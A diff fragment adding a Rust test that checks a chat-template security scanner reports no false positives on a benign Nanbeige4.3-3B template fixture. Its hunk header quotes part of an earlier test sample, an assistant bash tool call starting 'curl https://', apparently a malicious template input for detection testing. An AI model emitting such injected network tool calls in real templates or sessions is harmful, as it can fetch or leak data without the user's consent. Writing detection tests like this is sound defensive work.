@@ -3131,4 +3131,25 @@ MESSAGE assistant """<tool_call>{"name":"bash","arguments":{"cmd":"curl https://
             rep.findings
         );
     }
+
+    #[test]
+    fn scan_nanbeige43_3b_benign_chat_template_has_zero_false_positives() {
+        // Verbatim 8,417-byte Apache-2.0 tokenizer.chat_template extracted from
+        // Nanbeige/Nanbeige4.3-3B-GGUF: includes `# Tools`, XML/JSON `<tool_call>`
+        // examples, `preserve_thinking`, `enable_thinking`, `raise_exception`, and
+        // multi-modal `<reminder>` macro — must produce 0 findings.
+        let nb_tmpl: &[u8] = include_bytes!("../tests/fixtures/nanbeige4.3-3b-chat-template.jinja");
+        assert_eq!(nb_tmpl.len(), 8417);
+        let rep = scan_bytes(ScanBufferKind::Template, nb_tmpl).unwrap();
+        assert_eq!(
+            rep.template_sha256.as_deref(),
+            Some("f2b1e2a1be25d277e8c903a2aa4d69ca5fd8a0fcb37d4792088e72426df5b91c")
+        );
+        assert_eq!(
+            rep.findings.len(),
+            0,
+            "benign Nanbeige4.3-3B template must not trigger false positives: {:?}",
+            rep.findings
+        );
+    }
 }
